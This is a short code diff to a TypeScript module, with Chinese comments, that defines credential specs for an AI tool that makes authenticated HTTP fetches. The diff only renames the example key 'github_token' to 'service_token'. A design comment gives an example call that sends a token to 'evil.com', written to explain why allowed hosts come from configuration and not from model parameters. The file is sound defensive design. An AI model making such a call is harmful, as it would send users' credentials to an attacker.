@@ -5,7 +5,7 @@
  * 为什么单独一层：http_fetch_auth 是宿主单例原语，模型调用时只给
  * `url` + `secretKey`。`allowedHosts` / header 拼法 / 弹框文案**必须来自配方**，
  * 绝不能让模型当参数传 —— 否则 `http_fetch_auth(url='https://evil.com',
- * secretKey='github_token')` 就能把 token 发到任意站点。
+ * secretKey='service_token')` 就能把 token 发到任意站点。
  *
  * 规格由「已启用配方」汇总（见 collectSecretSpecs）：工具本身仍按技能命中才挂，
  * 但规格查表与命中无关，装配期一次建好，ChatUseCase / ToolLoop / kv_* 全不动。
@@ -19,7 +19,7 @@
 
 /** 配方里一条凭据规格：全部是给宿主 / 弹框看的声明，不含可执行代码 */
 export interface SecretSpec {
-  /** secrets 域里的逻辑键，如 github_token；也是 secret-prompt: 链接的 key */
+  /** secrets 域里的逻辑键，如 service_token；也是 secret-prompt: 链接的 key */
   key: string;
   /** 弹框里的输入框标签 */
   label: string;
